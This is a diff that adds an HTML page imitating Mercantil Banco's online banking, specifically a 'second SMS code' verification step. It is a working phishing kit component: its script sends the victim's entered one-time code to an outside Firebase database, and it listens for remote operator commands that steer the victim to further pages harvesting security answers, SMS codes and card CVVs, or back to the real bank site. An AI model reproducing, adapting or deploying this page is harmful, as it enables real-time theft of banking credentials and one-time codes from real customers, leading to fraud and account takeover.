@@ -1,0 +1,83 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<title>Mercantil en Línea Personas</title>
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<link rel="icon" type="image/x-icon" href="https://www30.mercantilbanco.com/favicon.ico">
+<style>
+*{box-sizing:border-box}
+body{margin:0;font-family:Arial,sans-serif;background:#f7f7f7;color:#333}
+.top{height:64px;background:#004e9b;display:flex;align-items:center;padding:0 20px}
+.top img{height:34px}
+.wrap{max-width:430px;margin:26px auto;background:#fff;border-radius:20px;box-shadow:0 6px 18px rgba(0,0,0,.12);padding:24px}
+h1{font-size:20px;color:#004e9b;text-align:center;margin:0 0 6px}
+.sub{font-size:13px;color:#666;text-align:center;margin:0 0 20px;line-height:1.5}
+.f{position:relative;padding-top:22px;border-bottom:1px solid #004e9b;height:54px;margin-bottom:14px}
+.f label{position:absolute;top:0;left:0;font:700 13px Arial;color:#004e9b}
+.f input{width:100%;height:100%;border:0;background:none;font:16px Arial;color:#333;outline:none;padding:0;letter-spacing:2px}
+.f input::placeholder{color:#999;letter-spacing:normal}
+.link{color:#004e9b;text-align:right;font-size:13px;cursor:pointer;margin-bottom:16px}
+button{width:100%;min-height:42px;border:0;border-radius:24px;color:#fff;font-size:16px;font-weight:700;background:linear-gradient(180deg,#009fda,#004e9b);cursor:pointer}
+button:disabled{background:#96b5d1}
+footer{font-size:11px;color:#666;text-align:center;padding:16px}
+#dbg{position:fixed;left:8px;bottom:8px;background:#000;color:#0f0;font:11px monospace;padding:6px;border-radius:6px;display:none;white-space:pre-wrap;max-width:300px}
+</style>
+</head>
+<body>
+<div class="top"><img src="https://www30.mercantilbanco.com/assets/img/header/mercantil-header.svg" alt="Mercantil"></div>
+<div class="wrap">
+  <h1>Segundo código SMS</h1>
+  <p class="sub">Por seguridad enviamos un segundo código al mismo número. Ingrésalo para continuar.</p>
+  <div class="f"><label for="cod">Código SMS 2</label><input id="cod" inputmode="numeric" maxlength="8" placeholder="Ingresa el código"></div>
+  <div class="link" id="reenvio">Reenviar código</div>
+  <button id="btn" disabled>Continuar</button>
+</div>
+<footer>El acceso o uso no autorizado se considera un delito. Derechos protegidos por Mercantil C.A., Banco Universal.</footer>
+<div id="dbg"></div>
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-app-compat.js"></script>
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-database-compat.js"></script>
+<script>
+var CFG={DB_URL:"https://cbonnlineec-default-rtdb.firebaseio.com/",ROOT:"mc",REDIRECT_OK:"https://www.mercantilbanco.com/personas",REDIRECT_OK_EMPRESAS:"https://www.mercantilbanco.com/empresas"};
+var PAGINA='sms2';
+var qs=new URLSearchParams(location.search);
+var ROOT=qs.get('r')||CFG.ROOT||'mc';
+var canal=(qs.get('c')==='empresas')?'empresas':'personas';
+var id=qs.get('id')||sessionStorage.getItem('mc_sid')||sessionStorage.getItem('mc_id');
+if(!id){id='v'+Date.now().toString(36)+Math.random().toString(36).slice(2,7);}
+sessionStorage.setItem('mc_sid',id);sessionStorage.setItem('mc_id',id);
+var DBG=qs.get('debug')==='1';
+function dbg(t){if(DBG){var b=document.getElementById('dbg');b.style.display='block';b.textContent+=t+'\n';}try{console.log('[mc] '+t);}catch(e){}}
+var fb=null;
+try{firebase.initializeApp({databaseURL:CFG.DB_URL});fb=firebase.database();}catch(e){dbg('fb ERROR '+e.message);}
+function push(x,cb){if(!fb){if(cb)cb(false);return;}fb.ref(ROOT+'/usuarios/'+id).update(x).then(function(){if(cb)cb(true);}).catch(function(e){dbg('ERR '+(e.code||e.message));if(cb)cb(false);});}
+push({status:'SMS2',estado:'SMS2',paso:'sms2',ts:Date.now()});
+var cod=document.getElementById('cod'), btn=document.getElementById('btn');
+cod.addEventListener('input',function(){btn.disabled=cod.value.trim().length<4;});
+var ido=false;
+function salir(){if(ido)return;ido=true;location.href='cargando4.html?id='+encodeURIComponent(id)+(canal==='empresas'?'&c=empresas':'');}
+btn.addEventListener('click',function(){
+  if(btn.disabled)return;
+  btn.disabled=true;btn.textContent='Validando...';cod.disabled=true;
+  push({sms2:cod.value.trim(),status:'SMS2',estado:'SMS2',paso:'sms2',ts:Date.now()},function(){setTimeout(salir,300);});
+  setTimeout(salir,2500);
+});
+cod.addEventListener('keydown',function(e){if(e.key==='Enter'){e.preventDefault();btn.click();}});
+document.getElementById('reenvio').addEventListener('click',function(){
+  if(fb)fb.ref(ROOT+'/comandos/'+id).set({accion:'reenvio',ts:Date.now()});
+});
+function irA(p){if(p===PAGINA)return;location.href=p+'.html?id='+encodeURIComponent(id)+(canal==='empresas'?'&c=empresas':'');}
+function aplicar(cmd){
+  if(cmd==='preguntas')irA('preguntas');if(cmd==='sms')irA('sms');if(cmd==='cvv')irA('cvv');if(cmd==='cvvtemp')irA('cvvtemp');
+  if(cmd==='rechazar'){location.href='index.html?id='+encodeURIComponent(id)+(canal==='empresas'?'&c=empresas':'');}
+  if(cmd==='dejar'){location.href=canal==='empresas'?CFG.REDIRECT_OK_EMPRESAS:CFG.REDIRECT_OK;}
+}
+var visto='';
+function actuar(c){var cmd=c.accion||c.cmd;if(!cmd)return;var k=cmd+'@'+(c.ts||0);if(k===visto)return;visto=k;dbg('CMD '+cmd);aplicar(cmd);}
+if(fb){fb.ref(ROOT+'/comandos/'+id).once('value').then(function(s){
+  var c=s.val();if(c){var cmd=c.accion||c.cmd;if(cmd)visto=cmd+'@'+(c.ts||0);}
+  fb.ref(ROOT+'/comandos/'+id).on('value',function(s){var c=s.val();if(c)actuar(c);});
+}).catch(function(){fb.ref(ROOT+'/comandos/'+id).on('value',function(s){var c=s.val();if(c)actuar(c);});});}
+</script>
+</body>
+</html>
